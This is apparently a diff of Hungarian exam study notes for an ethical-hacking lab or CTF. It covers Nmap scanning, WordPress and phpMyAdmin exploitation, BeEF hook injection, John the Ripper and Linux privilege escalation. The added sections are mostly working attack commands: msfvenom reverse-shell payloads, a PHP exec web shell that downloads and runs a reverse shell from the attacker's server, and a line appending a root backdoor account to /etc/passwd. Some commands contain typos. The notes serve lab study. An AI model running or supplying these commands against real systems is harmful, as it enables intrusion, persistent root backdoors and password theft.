@@ -2,7 +2,7 @@ utolsó frissítés dátuma: 2026.11.03 16:00
 
 Linkek:
 - **Reverse Shell Generator (A legpraktikusabb eszköz):** [revshells.com](https://www.google.com/goto?url=CAESVwHrOzAVoYHVVw6ZI3yKAfUk_jnUXLeT4rU0qOgumsBic6R3AzRSIWLMkiepmXwWbnIhd1uXIj47lF23XlJnv7mSpIaHr9u_NSDGpvvwVTrVTbt87qCXwg) - Interaktív felület, ahol csak beírod az IP-det és a portodat, és azonnal legenerálja neked az összes létező nyelven (Bash, Python, PHP, Netcat, Ncatt, Msfvenom) a kész parancsokat.
-- **A jegyzetedben lévő fő forrás:** Internal All The Things - Reverse Shell Cheat Sheet - Kiváló gyűjtemény a TTY shell stabilizálási trükkökkel együtt.
+- **Reverse shell gyűjtemény:** Internal All The Things - [Reverse Shell Cheat Sheet]([https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md](https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/)) - Kiváló gyűjtemény a TTY shell stabilizálási trükkökkel együtt.
 - **Payload All The Things:** [GitHub - PayloadAllTheThings](https://www.google.com/goto?url=CAEScAHrOzAVJljJoZewvMC3YHCDm2-3QZMJ7vQQz-gCn5nJWMp92u2wOgIniLmGfl_D_AG-8hS5lj6QDif6tt07ugW3CtVFr5dtTMM6-fcfwIUImQg3NW8MUPKCASvCR_ZDr1mV8UNkbruml2JPoGMg4go) - A kiberbiztonsági szakma egyik legnagyobb "szentírása". Külön web shell, fordított shell és fájlfeltöltési (File Upload) megkerülési technikákkal.
 - **Nmap Hivatalos Csalólap:** [Nmap Reference Guide](https://www.google.com/goto?url=CAESWwHrOzAVmosdFHlmcQyw5Lv3si5nlTFCWUeVHBw_uIhD99w3XSSTwmxdpIWHEOPQeKeyO_lSU1_mbjp26cTx9GYMIQZlg7tbLA1MTvQG316SO0ZqvpwJqNu52Ho) - Minden létező scan típus és időzítési flag pontos leírása.
 
@@ -12,11 +12,14 @@ Linkek:
 Ha a célpont tűzfala blokkolja az ICMP (ping) kéréseket, az Nmap alapértelmezetten "halottnak" láthatja a gazdagépet. Ezt a `-Pn` kapcsolóval lehet megkerülni (kihagyja a host discovery fázist).
 
 ```shell
+OWN=
+TARGET=
+
 # Alapvető portpásztázás a megadott tartományon, ping nélkül
-sudo nmap -Pn -p <RANGE> <TARGET_IP>
+sudo nmap -Pn -p <RANGE> $TARGET
 
 # Ping letiltása és gyors szkennelés
-nmap -Pn <TARGET_IP>
+nmap -Pn $TARGET
 
 # Saját gépen futó listenerek ellenőrzése (nyitott TCP portok és a hozzájuk tartozó folyamatok)
 ss -tlpn
@@ -88,7 +91,7 @@ python3 -m http.server 8000
 nc -lvp 4444
 ```
 
-4. PHP web shell / végrehajtó script írása
+4. PHP web shell / végrehajtó script írása !!!
 
 _(Javítás: Fontos, hogy a python szervered a **8000-es porton fut**, így a PHP scriptben a `wget` parancsnál kötelező kitenni a portot, különben a célszerver a 80-as alapértelmezett porton keresné a fájlt! Továbbá érdemes a hátterezést `&` jelet kitenni a végére, nehogy a weboldal betöltése lefagyjon.)_
 
@@ -258,143 +261,384 @@ msf6 exploit(...) > exploit
 Sikeres futás esetén egy interaktív **Meterpreter** sessiont kapunk, ami sokkal több beépített funkcióval rendelkezik, mint egy sima Netcat (`nc`) kapcsolat.
 
 ---
-A beküldött jegyzeteid és a kódjaid logikája teljesen jó kiindulási alapot adnak, látszik, hogy érted a folyamat egymásra épülését (felderítés → hozzáférés → stabilizálás). Azonban kódminőségi és gyakorlati szempontból van néhány kritikus pont, amelyeken a ZH-n pontokat veszíthetsz, vagy a laborban elakadhatsz.
 
-Az alábbiakban elemzem a kódodat, majd összegyűjtöm a ZH-ra legfontosabb etikus hackelési technikákat és elméleti alapokat.
+# WordPress ThecartPress Exploit
+
+## 1. Felderítés
+
+- Cél weboldal CMS-ének azonosítása (pl. `wpscan` vagy manuális nézegetés: `/wp-content/plugins/`)
+- Plugin verzió megállapítása (ThecartPress plugin)
+
+## 2. Exploit keresése
+
+- **exploit-db.com** – keresés: "ThecartPress"
+- A talált exploit általában SQL injection vagy file upload / RCE típusú sebezhetőséget ír le a plugin egy konkrét verziójára
+
+## 3. Exploit leírásának elolvasása
+
+- Exploit-db oldalon mindig ott a **pontos használati útmutató** (paraméterek, endpoint, payload formátuma) — ezt kell követni lépésről lépésre, mert verziónként eltérhet a pontos útvonal/paraméter
+
+## 4. Futtatás (általános minta)
+
+```bash
+python3 <FILE>.py $TARGET <PARAMETERS>
+```
+
+- Ha SQLi típusú: gyakran adatbázis-tartalom (pl. admin hash) kinyerésére használható
+- Ha file upload/RCE típusú: webshell feltöltésére, majd parancsvégrehajtásra ad lehetőséget
+
+## 5. Következő lépés
+
+Sikeres kihasználás után ugyanaz a logika, mint a phpMyAdmin esetnél:
+
+- interaktív shell felupgrade-elése (`pty.spawn`)
+- LinPEAS futtatása privilege escalationhoz
 
 ---
 
-# További etikus hackelési technikák a ZH-ra
+# BeEF Framework (Browser Exploitation Framework)
 
-A WordPress-specifikus módszereken túl a kiberbiztonsági vizsgákon (mint a Certified Ethical Hacker vagy az egyetemi laborok) az alábbi témakörök fordulnak elő a leggyakrabban:
+## 1. Mi ez?
 
-1. TTY Shell teljes körű stabilizálása (Hogy működjön az iránygomb és a TAB)
+A BeEF egy **kliens oldali (JavaScript alapú)** exploitation keretrendszer — nem a szervert, hanem az **áldozat böngészőjét** célozza meg egy "hook" JS scripten keresztül.
 
-A `python3 -c 'import pty; pty.spawn("/bin/bash")'` parancs után a shell még mindig instabil: ha megnyomod a `CTRL+C`-t, kilép a Netcat, és nem működik a nyílbillentyű sem. A laborban a következő lépéssorozatot várják el:
+## 2. Indítás
 
-1. Miután megvan a python pty shell, nyomj **`CTRL+Z`**-t (ez háttérbe teszi a netcat-et).
-2. A saját (kali) terminálodba írd be: **`stty raw -echo; fg`** majd nyomj Entert (ez átadja a billentyűzet-kezelést).
-3. Írd be: **`reset`** és nyomj Entert.
-4. Végül add ki ezeket a környezeti változókat:
-
-```shell
-export SHELL=bash
-export TERM=xterm-256color
+```bash
+sudo beef-xss
 ```
 
-_Ezután már működni fognak a nyilak, a TAB kiegészítés és a szövegszerkesztők (nano/vi) a célszámítógépen._
+- Ez elindítja a BeEF szervert, és ad egy admin felület URL-t (pl. `http://127.0.0.1:3000/ui/panel`) + egy hook script URL-t (`http://<OWN_IP>:3000/hook.js`)
 
-2. Lokális jogosultságemelés (Privilege Escalation) felderítése
+## 3. Hook befecskendezése (horogbaejtés)
 
-Miután a webes sebezhetőségen (pl. WordPress) keresztül bejutottál mint alacsony jogú felhasználó (`www-data`), a cél a `root` jog megszerzése. Erre a ZH-n ezeket fogják kérdezni:
+A hook.js-t be kell juttatni az áldozat által megnyitott oldalba, pl.:
 
-- **SUDO jogok ellenőrzése:** `sudo -l` (Megnézni, hogy a jelenlegi felhasználó futtathat-e bármit rootként jelszó nélkül).
-- **SUID bites fájlok keresése:** Olyan programok, amik a tulajdonos (root) jogaival futnak.
-```shell
-find / -perm -4000 -type f 2>/dev/null
+```html
+<script src="http://<OWN_IP>:3000/hook.js"></script>
 ```
 
-- **GTFOBins használata:** Ha találsz egy olyan SUID programot vagy sudo jogot, mint a `find`, `less`, `awk` vagy `nano`, keresd ki a [GTFOBins](https://www.google.com/goto?url=CAESWAHrOzAVOIwwFG0mNtJB_iN_1SgYFH9-UweW48xM9VFRQXGNVE3exZf3B4qu9FHcgYaMo1jwE5NIUTieB7D1kwwgZLZVg8Aqsl9O3IHjpnnnuuInVW_CUl4) oldalon a megfelelő parancsot, amivel azonnal root shellt kapsz.
+Tipikus forgatókönyvek (oktatási/teszt környezetben):
 
-3. SQL Injekció (SQLi) manuálisan és automatizáltan
+- Stored XSS sebezhető felületbe beszúrva (pl. egy sebezhető kommentmezőbe)
+- Saját, kontrollált teszt HTML oldalba ágyazva
 
-Ha a felderítés során bejelentkezési űrlapot vagy keresőt találsz, az SQLi az elsődleges célpont.
+## 4. Admin panel használata
 
-- **Manuális teszt:** `' OR 1=1 -- -` vagy `' UNION SELECT NULL, NULL -- -` (oszlopok számának kiderítése).
-- **Automatizált (Sqlmap):** Ha találsz egy sebezhető URL-t (pl. `http://target/page.php?id=1`):
+Miután az áldozat böngészője betölti a hook-ot, megjelenik a BeEF admin felületen "online browser"-ként:
 
-```shell
-sqlmap -u "http://target/page.php?id=1" --dbs --batch
-```
-
-4. Kereszthivatkozások és Hasznos Linkek a felkészüléshez
-
-- **GTFOBins:** [gtfobins.github.io](https://www.google.com/goto?url=CAESWAHrOzAVOIwwFG0mNtJB_iN_1SgYFH9-UweW48xM9VFRQXGNVE3exZf3B4qu9FHcgYaMo1jwE5NIUTieB7D1kwwgZLZVg8Aqsl9O3IHjpnnnuuInVW_CUl4) – Nélkülözhetetlen a Linux jogosultságemeléshez (Privilege Escalation).
-- **PayloadAllTheThings (SQLInjekció):** [GitHub Link](https://www.google.com/goto?url=CAESjAEB6zswFYtk4gGa6TlyiJNDenpri7rv9MDgxInUm9nPb71B-tP1exScgfumLMxlDyPqF4mw3Mhr-z7EqMEw0e9mOeC-k3frSeLUBI-M6kt-v1hjbP4QgXXO54SYac5EXl12eoKSQTmUiS5bk9j7YtpEclq50lC0u301OoRlcHlPpulUUMdw29nvuSTPdQ) – Ha a vizsgán manuálisan kell kicsikarni egy adatbázist.
+- **Commands** fül → előre elkészített modulok (pl. social engineering, browser info gyűjtés, redirect, stb.)
+- Böngésző típusa/verziója alapján a BeEF megmutatja, mely modulok "működőképesek" (zöld ikon)
 
 ---
 
-1. Többgépes CTF Stratégia & Időmenedzsment
+# PHPMyAdmin feltörés – lépések összefoglalva
 
-- **Párhuzamosítás:** Ne várd meg, amíg az Nmap végez az első géppel. Indítsd el a pásztázást a teljes hálózati tartományra a háttérben, és mentsd el a kimenetet fájlba (`-oA` flag).
-- **Metodika:** Kövesd szigorúan az **Információgyűjtés ➔ Sebezhetőség-keresés ➔ Exploiterelés ➔ Jogosultságemelés ➔ Pivotálás** láncolatot.
+## 1. Célpont beállítása
+
+```bash
+TARGET=<TARGET_IP>
+```
+
+## 2. Exploit keresése és letöltése
+
+- PhpMyAdmin verzió meghatározása (pl. 4.8.1 – ismert sebezhetőség)
+- Exploit keresése az **exploit-db.com**-on a verzióhoz illeszkedő PHP exec/RCE exploitra
+- Exploit letöltése (pl. `pma.py`)
+- Az exploit leírásának (description) elolvasása, hogy lássuk a pontos paraméterezést
+
+## 3. Exploit futtatása
+
+```bash
+python3 pma.py <OWN_IP> 80 /phpmyadmin pma pmapass "ip a; uname -a"
+```
+
+- A `""` közötti rész a távoli gépen lefuttatandó parancs (itt: hálózati config + rendszerinfó lekérése)
+- Ez egy PHP kód-végrehajtási (RCE) sebezhetőséget használ ki a phpMyAdmin hitelesített felületén keresztül
+- Ezek után az `msfvenom`, `python3` és `nc` kódokat mindenképpen le kell futtatni
+
+## 4. Terminál "felupgrade"-elése (interaktív shell)
+
+A webshell/RCE sokszor nem interaktív — ezért:
+
+```bash
+python3 -c "import pty; pty.spawn('/bin/bash')"
+```
+
+Ez egy valódi, interaktívabb bash shellt ad.
+
+## 5. Privilege Escalation (PE) előkészítése
+
+- `msfvenom` segítségével payload generálása egy **másik terminálban** (pl. reverse shell vagy egyéb payload)
+- **LinPEAS** letöltése a célgépen jogosultság-kiterjesztési lehetőségek feltérképezéséhez:
+
+```bash
+wget http://<OWN_IP>:8000/linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh
+```
+
+(A saját gépeden közben egy egyszerű HTTP szervert kell futtatni, pl. `python3 -m http.server 8000`)
+
+## 6. Jogosultsági hibák vizsgálata
+
+- **ACL (Access Control List)** ellenőrzése:
+
+```bash
+ls -l /etc/passwd
+getfacl /etc/passwd
+```
+
+- A hozzáférést user/group ID alapján bírálja el a rendszer
+- **SUID / SGID / Sticky bit** keresése:
+
+```bash
+ls -l
+find / -perm -4000 -type f 2>/dev/null   # SUID
+find / -perm -2000 -type f 2>/dev/null   # SGID
+```
 
 ---
 
-2. Kulcsfontosságú CTF Technikák és Parancsok
+# John the Ripper – jelszó feltörés
 
-A. Hálózati felderítés (Gyors és hatékony)
+## 1. Hash formátum
 
-Ahelyett, hogy gépenként egyesével haladnál, az első 5 percben térképezd fel a teljes hálózatot:
+Linux `/etc/shadow`-stílusú sor (7 mező, kettősponttal elválasztva):
 
-```shell
-# Élő gépek gyors keresése pingeléssel a tartományon (pl. 10.10.10.0/24)
-nmap -sn 10.10.10.0/24 -oG ping_scan.txt
-
-# Az összes gép összes portjának gyors átnézése (szolgáltatás-verziók nélkül, csak nyitott portok)
-sudo nmap --min-rate 5000 -p- 10.10.10.0/24 -oA full_network_ports
+```
+user:<PASSWORD_HASH>:::::
 ```
 
-B. Webes felderítés (Sok gép esetén)
+A hash-t egy fájlba kell menteni (pl. `bobpassword.txt`).
 
-Ha több gépen is fut webszerver, a manuális nézegetés helyett használj automatizált screenshot-készítőt vagy gyors könyvtárkeresőt:
+## 2. Törés rockyou wordlistával
 
-```shell
-# Gobuster - sokkal gyorsabb, mint a dirb (ZH-n időt nyersz vele)
-# Telepítés ha nincs: sudo apt install gobuster
-gobuster dir -u http://<TARGET_IP> -w /usr/share/wordlists/dirb/common.txt -x php,txt,html -t 50
+```bash
+sudo john bobpassword.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=crypt
 ```
 
-C. Pivotálás (Pivoting) – Amikor a belső hálózatba kell ugrani
+- A `$y$` prefixű hash **yescrypt** típusú jelszóhash-re utal, ezért kell a `--format=crypt`
 
-Többgépes CTF-eknél szinte biztos, hogy az első gép feltörése után találsz egy második hálózati kártyát (pl. `eth1` vagy `ens38`), ami egy belső, rejtett hálózatra csatlakozik, amit a Kali gépedről közvetlenül nem érsz el.
+## 3. Eredmény megtekintése
 
-- **Chisel használata (A legstabilabb port-forward eszköz):**
-
- 1. _Saját gépeden (Kali):_ Indítsd el a Chisel szervert:
- 
-```shell
-chisel server -p 8002 --reverse
+```bash
+john --show bobpassword.txt
 ```
 
-2. _A feltört (áldozat) gépen:_ Juttasd fel a chisel binárist, és csatlakozz vissza:
+## 4. John → Hashcat átmenet
 
-```shell
-./chisel client <KALI_IP>:8002 R:socks
-```
-
-3. _Kali gépen:_ A `/etc/proxychains4.conf` fájl aljára írd be: `socks5 127.0.0.1 1080`.
-4. Ezután bármilyen parancsot futtathatsz a belső hálózati gépek ellen a `proxychains` előtaggal (pl. `proxychains nmap -Pn -sT -p 80 192.168.56.10`).
-
-D. Gyors Linux Privilege Escalation (Ha megvan az alacsony jogú shell)
-
-CTF-eken az idő szűke miatt nem éri meg mindent manuálisan keresni. Használd a **LinPEAS** scriptet.
-
-1. Saját gépeden indíts egy Python webszervert ott, ahol a `linpeas.sh` van.
-2. A feltört gépen futtasd memóriából (így nem hagy nyomot a lemezen, és gyorsabb):
-   
-```shell
-curl -s http://<KALI_IP>:8000/linpeas.sh | sh
-```
-
-3. **Mit nézz a kimenetben?** A **PIROS/SÁRGA** kiemelések 95%-ban azonnali root jogot jelentenek (pl. sebezhető kernel verzió, jelszavak konfigurációs fájlokban, vagy veszélyes SUID bitek).
+Ha a John lassú vagy nem támogatja a formátumot, a hash átvihető **Hashcat**-be (GPU-gyorsítás miatt gyorsabb lehet), a megfelelő mode (`-m`) kiválasztásával a hash típusának megfelelően.
 
 ---
 
-## Tipikus CTF / ZH Csapdák (Rabbit Holes)
-
-- **A "Látszat-sebezhetőség":** Találsz egy régi verziójú szolgáltatást, amire van exploit, de nem fut le. _Megoldás:_ Ellenőrizd a pontos architektúrát (`uname -m` vagy `file bináris`). Az x86 exploit nem fog futni x64-en, vagy fordítva.
-- **Tűzfalak és kimenő kapcsolatok:** A reverse shell elindul a célponton, de nem érkezik meg a Netcatodra. _Megoldás:_ A célszerver tűzfala blokkolhatja a szokatlan kimenő portokat (mint a 4444). Indítsd a Netcat listenert a **80-as, 443-as vagy 53-as** porton – ezeket a tűzfalak általában kiengedik.
+[gtfobins.github.com](https://gtfobins.org/)
+library hijacking
+path hijacking
 
 ---
 
-# A Metasploit előnyei több gépnél
+- ip - sérülékenység - route-válni (jogosultságok kell kapni)
+- flag-ek helye meg lesz adva pl.: /home/valami
+- 100 perces zh
+- Egy cél gép abban max 5 flag min 4
 
-Ha a ZH engedi a Metasploit használatát, több gép esetén a **Workspace** funkció életmentő.
+phpmyadmin SUIDbit keresése
+**gtfobins.org keresés**
+/etc/group
+/etc/shadow
+/etc/passwd + jog
+getfacl /etc/passwd
+cat /etc/passwd
+jelszó hash - john the ripper
+bob:HASH::::: -> bobpassw
+sudo john bobpassw --worldlist=/usr/share/wordlists/rockyou.txt --format=crypt
+su bob -> kapott jelszó
+sudo -l
+- szélességi keresés, vagy sudo 
+cd /home/bob
+find / -perm -u=s 2>/dev/null
+cat pw*
+echo 'import pty;print("shell indul");pty.spawn("/bin/bash")' > random.py
+sudo -u juliet /usr/bin/python3 /home/bob/file.py
+sudo -l
+find / -perm -u=s 2>/dev/null
+cd /home/juliet
+cat message_file
+program kimenete vizsgálat (pl. df-lesz a kimenet, struktúra)
+echo "bash" > df
+ls -l
+chmod 777 df
+./message_file
+export PATH=/home/juliet:<OLD_PATH>
+./message_file
+cat /etc/passwd -> josh
+- josh jelszava átírás
+hacker:x:0:0::/home/josh:/bin/bash
+openssl passwd -5 a -> 
 
+FONTOS KÓD!!!
 ```shell
-msf6 > workspace -a ZH_Feladatok    # Új munkaterület létrehozása
-msf6 > db_nmap -sS -sV 10.10.10.0/24 # Elmenti az nmap eredményeket az MSF adatbázisba
-msf6 > hosts                        # Kilistázza az összes talált gépet
-msf6 > services                     # Kilistázza az összes talált nyitott szolgáltatást port szerint
+echo 'hacker:$5$qvyo6OuqKbaI.O.Q$5qCbi1SLdcn8fmu1f9MhdLT.u52eOvFvR5TpTZqc8n3:0:0::/home/josh:/bin/bash' >> /etc/passwd
 ```
+
+su hacker
+
+root@reverse - max pont ötös :-)
+
+phpmyadmin jelszó és felhasználó
+!!! burpsuite 
+request send to intruder
+
+foxy proxy options 
+
+védekezésnek egyforma status code és egyforma length
+illetve a random string hosszak webfejlesztésnek
+
+
+
+---
+# 0. Saját és Target beállítása
+
+```bash
+OWN=
+TARGET=
+```
+
+# 1. Felderítés és Hálózati Scanek
+
+**Nmap (Alap és Ping letiltása `-Pn`):**
+
+```bash
+ping -c 4 <TARGET_IP>
+sudo nmap -Pn -p- <TARGET_IP>
+sudo nmap -sS -sV -p <RANGE> <TARGET_IP>
+```
+
+**Helyi portok ellenőrzése:**
+
+```bash
+ss -tlpn
+```
+
+**Webes könyvtárkeresés (Dirb):**
+
+```bash
+dirb http://<TARGET_IP>/ /usr/share/wordlists/dirb/common.txt
+dirb http://<TARGET_IP>/admin/ /usr/share/wordlists/dirb/common.txt -u admin:password123 -X .php -r
+```
+
+**WordPress Enumeráció (WPScan):**
+
+```bash
+sudo wpscan --url http://<TARGET_IP> -e at,ap,u
+sudo wpscan --url http://<TARGET_IP> -U admin -P /usr/share/wordlists/rockyou.txt
+```
+
+# 2. Reverse Shell & Kódvégrehajtás
+
+**1. Payload generálás (Saját gépen):**
+
+```bash
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<OWN_IP> LPORT=4444 -f elf > revshell.elf
+```
+
+**2. HTTP szerver indítása a fájl kiszolgálásához (Saját gépen):**
+
+```bash
+python3 -m http.server 8000
+```
+
+**3. Netcat Listener indítása (Második terminálban):**
+
+```bash
+nc -lvnp 4444
+```
+
+**4. Letöltés és futtatás a célszerveren (PHP Web Shell vagy RCE révén):**
+
+```bash
+cd /tmp
+rm -f revshell.elf
+wget http://<OWN_IP>:8000/revshell.elf
+chmod +777 revshell.elf
+./revshell.elf &
+```
+
+_(PHP verzió beillesztéshez)_:
+
+```php
+<?php
+exec('cd /tmp && rm -f revshell.elf && wget http://<OWN_IP>:8000/revshell.elf && chmod +777 revshell.elf && ./revshell.elf &');
+?>
+```
+
+**5. TTY Shell Stabilizálása (Ha megvan a Netcat kapcsolat):**
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+# 3. Jogosultság-kiterjesztés (Privilege Escalation)
+
+**Alapvető ellenőrzések:**
+
+```bash
+sudo -l
+find / -perm -u=s 2>/dev/null
+ls -l /etc/passwd
+getfacl /etc/passwd
+```
+
+**LinPEAS futtatása a gyors felderítéshez:**
+
+```bash
+wget http://<OWN_IP>:8000/linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh
+```
+
+**Jelszófeltörés John the Ripperrel (pl. /etc/shadow hash):**
+
+```bash
+# 1. Mentsd a hash-t egy fájlba (pl. bobpassw)
+sudo john bobpassw --worldlist=/usr/share/wordlists/rockyou.txt --format=crypt
+su bob
+```
+
+**Python SUID / Wrapper futtatás:**
+
+```bash
+echo 'import pty;print("shell indul");pty.spawn("/bin/bash")' > random.py
+sudo -u juliet /usr/bin/python3 /home/bob/file.py
+```
+
+# 4. Speciális Technikák
+
+### PATH Hijacking
+
+Ha egy emelt jogú szkript (pl. `./message_file`) hiányos útvonallal hív meg egy parancsot (pl. `df`):
+
+```bash
+echo "bash" > df
+chmod 777 df
+export PATH=$PWD:$PATH
+./message_file
+```
+
+### `/etc/passwd` Modifikáció (Root jog)
+
+Ha írhatod az `/etc/passwd` fájlt, hozz létre egy `hacker` nevű root (`0:0`) felhasználót:
+
+```bash
+# 1. Jelszó hash generálás (az 'a' jelszóhoz)
+openssl passwd -5 a
+
+# 2. Beszúrás az /etc/passwd végére
+echo 'hacker:$5$qvyo6OuqKbaI.O.Q$5qCbi1SLdcn8fmu1f9MhdLT.u52eOvFvR5TpTZqc8n3:0:0::/home/josh:/bin/bash' >> /etc/passwd
+
+# 3. Belépés root-ként
+su hacker
+```
+
+---
